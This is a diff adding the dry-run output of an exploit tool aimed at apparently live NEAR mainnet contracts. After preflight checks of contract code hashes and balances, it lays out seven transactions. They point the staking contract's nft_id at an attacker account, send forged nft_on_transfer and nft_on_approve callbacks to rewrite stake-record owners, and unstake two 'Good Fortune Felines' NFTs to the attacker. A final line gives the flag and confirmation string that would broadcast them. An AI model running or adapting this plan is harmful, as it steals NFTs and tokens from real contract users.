@@ -1,0 +1,124 @@
+{
+  "mode": "dry-run",
+  "rpc_url_env": "NEAR_RPC_URL (or public default)",
+  "attacker": "preview-account.near",
+  "preflight": {
+    "block_height": 231310640,
+    "block_hash": "4L6hMUxa2Yxrvg3nXYke8tyGqVpKwT3hVLajL6D2SDJP",
+    "timestamp": 1798602935452239000,
+    "gas_price": "100000000",
+    "checks": {
+      "code_hash_stake.nekotoken.near": {
+        "live": "HnTWHtbxtZkqASmA5skrFT7KTYrcycxF12pQqVQ8RyHJ",
+        "expected": "HnTWHtbxtZkqASmA5skrFT7KTYrcycxF12pQqVQ8RyHJ",
+        "ok": true
+      },
+      "code_hash_ft.nekotoken.near": {
+        "live": "D154D3CayBtfxtarvoKap7BsLVVGaeGkMxDg9gafLxS",
+        "expected": "D154D3CayBtfxtarvoKap7BsLVVGaeGkMxDg9gafLxS",
+        "ok": true
+      },
+      "code_hash_nft.goodfortunefelines.near": {
+        "live": "djpJTx8aHWrQxU6jFrMKda8Z4dGpQvxAcyfNkoVUkST",
+        "expected": "djpJTx8aHWrQxU6jFrMKda8Z4dGpQvxAcyfNkoVUkST",
+        "ok": true
+      },
+      "gff_stake_supply": "844",
+      "gff_oldft_supply": "195",
+      "stake_nft_id": "nft.goodfortunefelines.near",
+      "oldft_nft_id": "nft.goodfortunefelines.near",
+      "stake_neko_balance": "7010367034546621222046629101568",
+      "oldft_neko_balance": "8979120000000000000000000000000",
+      "tokens": {
+        "stake:1203": {
+          "gff_owner": "stake.nekotoken.near",
+          "stake_record_owner": "d7f724001050dae5672054ed73effaebb2b410383b9ff7283f24e733ab138e87"
+        },
+        "oldft:220": {
+          "gff_owner": "ft.nekotoken.near",
+          "oldft_record_owner": "softmoney.near"
+        }
+      }
+    },
+    "abort": null
+  },
+  "planned_actions": 7,
+  "estimated_gas_NEAR": 0.14,
+  "plan": [
+    {
+      "receiver": "stake.nekotoken.near",
+      "method": "set_nft_id",
+      "args": {
+        "account_id": "preview-account.near"
+      },
+      "gas": "200000000000000",
+      "deposit": "0",
+      "purpose": "overwrite stored nft_id to attacker-controlled account"
+    },
+    {
+      "receiver": "stake.nekotoken.near",
+      "method": "nft_on_transfer",
+      "args": {
+        "sender_id": "preview-account.near",
+        "previous_owner_id": "preview-account.near",
+        "token_id": "1203",
+        "msg": ""
+      },
+      "gas": "200000000000000",
+      "deposit": "0",
+      "purpose": "forged callback overwrites stake record owner for token 1203"
+    },
+    {
+      "receiver": "stake.nekotoken.near",
+      "method": "set_nft_id",
+      "args": {
+        "account_id": "nft.goodfortunefelines.near"
+      },
+      "gas": "200000000000000",
+      "deposit": "0",
+      "purpose": "restore real GFF nft_id so nft_unstake transfers pass"
+    },
+    {
+      "receiver": "stake.nekotoken.near",
+      "method": "nft_unstake",
+      "args": {
+        "token_id": "1203"
+      },
+      "gas": "200000000000000",
+      "deposit": "1",
+      "purpose": "transfer GFF 1203 from stake.nekotoken.near to attacker"
+    },
+    {
+      "receiver": "ft.nekotoken.near",
+      "method": "storage_deposit",
+      "args": {},
+      "gas": "200000000000000",
+      "deposit": "12500000000000000000000",
+      "purpose": "register attacker in old ft (refunded if already registered)"
+    },
+    {
+      "receiver": "ft.nekotoken.near",
+      "method": "nft_on_approve",
+      "args": {
+        "owner_id": "preview-account.near",
+        "token_id": "220",
+        "approval_id": 0,
+        "msg": ""
+      },
+      "gas": "200000000000000",
+      "deposit": "0",
+      "purpose": "forged callback overwrites old-ft stake record owner for token 220"
+    },
+    {
+      "receiver": "ft.nekotoken.near",
+      "method": "nft_unstake",
+      "args": {
+        "token_id": "220"
+      },
+      "gas": "200000000000000",
+      "deposit": "2",
+      "purpose": "transfer GFF 220 from ft.nekotoken.near to attacker"
+    }
+  ]
+}
+DRY-RUN ONLY: no transaction signed or broadcast. Set CONFIRM_BROADCAST=YES_EX286 and --broadcast to send.
